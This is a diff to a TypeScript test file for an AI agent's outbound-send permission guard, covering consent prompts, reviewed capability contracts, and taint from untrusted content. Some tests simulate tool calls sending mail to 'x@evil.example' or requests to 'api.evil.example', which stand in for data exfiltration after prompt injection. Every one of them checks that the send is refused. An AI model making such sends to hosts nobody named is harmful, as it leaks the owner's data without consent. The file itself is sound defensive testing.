@@ -26,7 +26,8 @@ import { mailTargets, hostTargets } from './send-target.js';
 import { currentCallOwnerKnownFor, currentCallTargetOrigin, type CallTargetOrigin } from './call-connection.js';
 import type { SendOrigin } from './origin-notices.js';
 import type { RequestPrincipal } from './request-principal.js';
-import { withAfterUntrusted, type CapabilityContract } from '../types/capability-contract.js';
+import type { CapabilityContract } from '../types/capability-contract.js';
+import { acceptedWorkflowContract, approvedRunContract, engineReadContract } from '../../tests/helpers/contract-brands.js';
 
 type Result = { content: unknown; is_error?: boolean };
 type Exec = { _executeOneInner(tc: unknown): Promise<Result> };
@@ -116,7 +117,7 @@ describe('in the owner\'s chat', () => {
     }
     for (const o of offered) {
       expect(o.options).toEqual(['allow', 'deny']);
-      expect(o.meta).toEqual({ blocked: true, consent: 'guard' });
+      expect(o.meta).toEqual({ blocked: true, consent: 'guard', consentLanguage: 'en' });
     }
     const tool = sender();
     const agent = agentOf({ tools: [tool], promptUser: asker('allow').fn, ownerKnown: owner('nothing named here') });
@@ -337,6 +338,17 @@ describe('where nobody can be asked, the send is refused and nothing is parked',
     await call(agent, 'mail_send', { to: ['anna@firma.ch'] });
     expect(tool.calls).toHaveLength(1);
   });
+
+  it('a send refused in a session of someone the owner let in is recorded for the run\'s end, with its target and origin', async () => {
+    const refused: unknown[] = [];
+    const origin: SendOrigin = { kind: 'readContent' };
+    const agent = agentOf({ tools: [sender()], promptUser: asker('allow').fn, principal: MANDATE, ownerKnown: owner('anna@firma.ch'), sendOrigin: origin, onOriginRefused: (r: unknown) => refused.push(r) });
+    await call(agent, 'mail_send', { to: ['x@evil.example'] });
+    expect(refused).toEqual([{ targets: { values: ['x@evil.example'], unreadable: false }, noun: 'mail', origin }]);
+    // CONTROL: a sent target records nothing.
+    await call(agent, 'mail_send', { to: ['anna@firma.ch'] });
+    expect(refused).toHaveLength(1);
+  });
 });
 
 describe('a reviewed contract\'s hosts, for that run only', () => {
@@ -348,7 +360,7 @@ describe('a reviewed contract\'s hosts, for that run only', () => {
   // batch arms the latch before the contract is read, which then withholds it.
   it('a host a reviewed contract names exactly goes out unasked; a subdomain of it does not', async () => {
     const tool = sender('http_write', { requiresConfirmation: false });
-    const agent = agentOf({ tools: [tool], autonomy: 'autonomous', capabilityContract: contract('reviewed', 'api.firma.ch') });
+    const agent = agentOf({ tools: [tool], autonomy: 'autonomous', capabilityContract: acceptedWorkflowContract(contract('reviewed', 'api.firma.ch')) });
     const first = await call(agent, 'http_write', { url: 'https://api.firma.ch/v1' });
     expect(String(first.content)).toBe('sent');
     expect(tool.calls).toHaveLength(1);
@@ -358,12 +370,75 @@ describe('a reviewed contract\'s hosts, for that run only', () => {
   });
 
   it('a contract nobody reviewed, or a pattern with a wildcard, names no owner-known host', async () => {
-    for (const c of [contract('authorship', 'api.firma.ch'), contract(undefined, 'api.firma.ch'), contract('reviewed', '*.firma.ch')]) {
+    for (const c of [contract('authorship', 'api.firma.ch'), contract(undefined, 'api.firma.ch'), acceptedWorkflowContract(contract('reviewed', '*.firma.ch'))]) {
       const tool = sender('http_write', { requiresConfirmation: false });
       const agent = agentOf({ tools: [tool], autonomy: 'autonomous', capabilityContract: c });
       await call(agent, 'http_write', { url: 'https://api.firma.ch/v1' });
       expect(tool.calls).toEqual([]);
     }
+  });
+
+  // The field says reviewed in every one of these: only a contract a person accepted, as the engine
+  // checked it, names a host the owner knows.
+  it.each([
+    ['the field alone, with no acceptance the engine checked', () => contract('reviewed', 'api.firma.ch')],
+    ['a bulk run\'s read contract, which no person accepted', () => engineReadContract(contract('reviewed', 'api.firma.ch'))],
+    ['a copy of an accepted contract, spread into a new object', () => ({ ...acceptedWorkflowContract(contract('reviewed', 'api.firma.ch')) })],
+  ])('names no owner-known host for %s', async (_label, c) => {
+    const tool = sender('http_write', { requiresConfirmation: false });
+    const agent = agentOf({ tools: [tool], autonomy: 'autonomous', capabilityContract: c() });
+    const refused = await call(agent, 'http_write', { url: 'https://api.firma.ch/v1' });
+    expect(tool.calls).toEqual([]);
+    expect(String(refused.content)).toContain('Not sent: the owner did not name "api.firma.ch"');
+  });
+
+  it('names the host of an approved bulk run\'s contract, which a person accepted', async () => {
+    const tool = sender('http_write', { requiresConfirmation: false });
+    const agent = agentOf({ tools: [tool], autonomy: 'autonomous', capabilityContract: approvedRunContract(contract('reviewed', 'api.firma.ch')) });
+    expect(String((await call(agent, 'http_write', { url: 'https://api.firma.ch/v1' })).content)).toBe('sent');
+    expect(tool.calls).toHaveLength(1);
+  });
+});
+
+describe('a send refused while the grant is withheld only for the workflow\'s unrecorded origin', () => {
+  const contract = (host: string): CapabilityContract => ({
+    version: 1, origin: 'reviewed', grantedTools: ['http_request'], httpMethods: ['POST'], hostPatterns: [host], pathPatterns: ['/*'], paramConstraints: {},
+  });
+  /** A step of a run that counts as after outside content only for that, with a reviewed grant. */
+  /** `guardedPost`: the send is an `http_request` POST the permission guard refuses, not one the
+   *  origin check refuses for lack of anyone to ask. */
+  const step = (o: { grant?: boolean; holds?: boolean; ownerKnown?: OwnerKnownTargets; guardedPost?: boolean } = {}): { agent: Agent; refused: Array<Record<string, unknown>> } => {
+    const refused: Array<Record<string, unknown>> = [];
+    const agent = agentOf({
+      tools: [o.guardedPost === true ? sender('http_request', { requiresConfirmation: false }) : sender('http_write')], autonomy: 'autonomous',
+      ...(o.grant !== false ? { capabilityContract: acceptedWorkflowContract(contract('api.firma.ch')) } : {}),
+      ...(o.ownerKnown !== undefined ? { ownerKnown: o.ownerKnown } : {}),
+      unrecordedOrigin: { holds: () => o.holds !== false, withheld: () => {} },
+      onOriginRefused: (r: Record<string, unknown>) => refused.push(r),
+    });
+    (agent as unknown as { _conversationSawUntrusted: boolean })._conversationSawUntrusted = true;
+    // As a batch takes it when it starts: `http_request` is an outside-content tool, and outside a
+    // batch its own dispatch would count as a read of this step before the grant is read.
+    Object.assign(agent as unknown as Record<string, unknown>, { _taintBeforeBatch: true, _ownReadBeforeBatch: false });
+    return { agent, refused };
+  };
+
+  it.each([['the origin check refuses with no one to ask', false], ['the permission guard refuses', true]] as const)('says so on a send %s', async (_how, guardedPost) => {
+    const { agent, refused } = step({ guardedPost });
+    await call(agent, guardedPost ? 'http_request' : 'http_write', { url: 'https://api.firma.ch/v1', method: 'POST', body: '{}' });
+    expect(refused).toHaveLength(1);
+    expect(refused[0]!['grantWithheldUnrecorded']).toBe(true);
+  });
+
+  it.each([
+    ['with no grant at all', { grant: false }],
+    ['once the run counts as after outside content for more than that', { holds: false }],
+    ['whose source could not be read', { ownerKnown: OwnerKnownTargets.of({ ownerTexts: () => { throw new Error('closed'); } }) }],
+  ] as const)('does not say so for a send %s', async (_label, o) => {
+    const { agent, refused } = step(o);
+    await call(agent, 'http_write', { url: 'https://api.firma.ch/v1', method: 'POST', body: '{}' });
+    expect(refused).toHaveLength(1);
+    expect(refused[0]!['grantWithheldUnrecorded']).toBeUndefined();
   });
 });
 
@@ -509,9 +584,9 @@ describe('bash after outside content: a command no rule names is asked about, an
   });
 
   it('a capability contract that names bash and holds after outside content does not lift the question', async () => {
-    const contract = withAfterUntrusted({
+    const contract = acceptedWorkflowContract({
       version: 1, origin: 'reviewed', grantedTools: ['bash', 'http_request'], httpMethods: ['GET', 'POST'], hostPatterns: ['*'], pathPatterns: ['/*'], paramConstraints: {},
-    }, true);
+    }, { afterUntrusted: true });
     const ask = asker('deny');
     const tool = bash();
     const agent = agentOf({ tools: [tool], promptUser: ask.fn, autonomy: 'autonomous', capabilityContract: contract });
@@ -593,5 +668,68 @@ describe('a refusal keeps its own answer when its result event throws', () => {
     expect(String(result.content)).toContain('Not sent: the owner did not name "api.evil.example"; it came from the workflow "Abgleich".');
     expect(String(result.content)).not.toContain('stream gone');
     expect(logged).toEqual(['[lynox:agent] a http_request call has settled, but its result event could not be delivered (Error)\n']);
+  });
+});
+
+describe('a send that is a read when the owner makes it (`sendIsOwnerRead`)', () => {
+  /** A `POST` that declares its host as a send target and, by its flag, a read for the owner. */
+  function storeReader(read: boolean | 'throws'): ToolEntry & { calls: number } {
+    const tool = {
+      calls: 0,
+      definition: { name: 'http_request', description: 'http_request', input_schema: { type: 'object', properties: {}, additionalProperties: true } },
+      sendTargets: (input: { url: string }) => hostTargets(input.url),
+      sendTargetsWhenLatched: (input: { url: string }) => hostTargets(input.url),
+      sendIsOwnerRead: () => { if (read === 'throws') throw new Error('unreadable'); return read; },
+      handler: async () => { tool.calls++; return 'read'; },
+    };
+    return tool as unknown as ToolEntry & { calls: number };
+  }
+  const URL = 'https://acme.myshopify.com/admin/api/2025-10/graphql.json';
+
+  it('the owner\'s read of a host they did not name is not asked about in a clean chat, and runs', async () => {
+    const tool = storeReader(true);
+    const ask = asker('deny');
+    const agent = agentOf({ tools: [tool], promptUser: ask.fn, ownerKnown: owner('list my products') });
+    const result = await call(agent, 'http_request', { url: URL, method: 'POST', body: '{}' });
+    expect(ask.asked).toEqual([]);
+    expect(tool.calls, String(result.content)).toBe(1);
+  });
+
+  it('CONTROL: the same call without the flag is asked about as a send, and does not run without a yes', async () => {
+    const tool = storeReader(false);
+    const ask = asker('deny');
+    const agent = agentOf({ tools: [tool], promptUser: ask.fn, ownerKnown: owner('list my products') });
+    await call(agent, 'http_request', { url: URL, method: 'POST', body: '{}' });
+    expect(ask.asked).toHaveLength(1);
+    expect(tool.calls).toBe(0);
+  });
+
+  it('a flag that throws counts as no read: asked about as a send', async () => {
+    const tool = storeReader('throws');
+    const ask = asker('deny');
+    const agent = agentOf({ tools: [tool], promptUser: ask.fn, ownerKnown: owner('list my products') });
+    await call(agent, 'http_request', { url: URL, method: 'POST', body: '{}' });
+    expect(ask.asked).toHaveLength(1);
+    expect(tool.calls).toBe(0);
+  });
+
+  it('a helper\'s same call keeps its send target and is refused, as any send to a host nobody named', async () => {
+    const tool = storeReader(true);
+    const ask = asker('allow');
+    const agent = agentOf({ tools: [tool], promptUser: ask.fn, ownerKnown: owner('list my products'), principal: MANDATE });
+    const result = await call(agent, 'http_request', { url: URL, method: 'POST', body: '{}' });
+    expect(tool.calls).toBe(0);
+    expect(result.is_error).toBe(true);
+  });
+
+  it('after outside content, the owner\'s read of a host nobody named is asked about as a read', async () => {
+    const tool = storeReader(true);
+    const ask = asker('deny');
+    const agent = agentOf({ tools: [tool], promptUser: ask.fn, ownerKnown: owner('list my products') });
+    agent.noteUntrustedData();
+    await call(agent, 'http_request', { url: URL, method: 'POST', body: '{}' });
+    expect(ask.asked).toHaveLength(1);
+    expect(ask.asked[0]!.question).toMatch(/read/i);
+    expect(tool.calls).toBe(0);
   });
 });
